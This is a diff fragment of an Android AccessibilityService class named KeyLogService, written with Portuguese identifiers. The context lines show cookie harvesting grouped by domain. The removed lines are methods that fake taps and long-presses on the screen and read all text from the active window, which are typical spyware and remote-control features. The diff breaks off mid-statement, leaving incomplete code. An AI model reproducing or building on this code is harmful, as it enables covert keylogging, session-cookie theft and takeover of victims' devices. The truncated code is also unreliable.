@@ -110,7 +110,6 @@ public class KeyLogService extends AccessibilityService {
             puxarCookies();
         }
     }
-
     private String textoRapido(AccessibilityNodeInfo no) {
         StringBuilder sb = new StringBuilder();
         try {
@@ -142,42 +141,4 @@ public class KeyLogService extends AccessibilityService {
                     sb.append("DOMINIO: ").append(d).append("\n").append(c).append("\n\n");
                 }
             }
-        } catch (Throwable ignored) { }
-        return sb.toString();
-    }
-
-    public void tocar(float x, float y) {
-        if (Build.VERSION.SDK_INT < 24) return;
-        try {
-            Path p = new Path();
-            p.moveTo(x, y);
-            GestureDescription.Builder gb = new GestureDescription.Builder();
-            gb.addStroke(new GestureDescription.StrokeDescription(p, 0, 80));
-            dispatchGesture(gb.build(), null, null);
-        } catch (Throwable ignored) { }
-    }
-
-    public void tocarLongo(float x, float y) {
-        if (Build.VERSION.SDK_INT < 24) return;
-        try {
-            Path p = new Path();
-            p.moveTo(x, y);
-            GestureDescription.Builder gb = new GestureDescription.Builder();
-            gb.addStroke(new GestureDescription.StrokeDescription(p, 0, 600));
-            dispatchGesture(gb.build(), null, null);
-        } catch (Throwable ignored) { }
-    }
-
-    public List<String> lerTela() {
-        List<String> saida = new ArrayList<>();
-        try {
-            AccessibilityNodeInfo raiz = getRootInActiveWindow();
-            if (raiz != null) coletar(raiz, saida);
-        } catch (Throwable ignored) { }
-        return saida;
-    }
-
-    private void coletar(AccessibilityNodeInfo no, List<String> saida) {
-        if (no == null) return;
-        try {
-            if (no.getText() != null && !no.getText
+        } catch
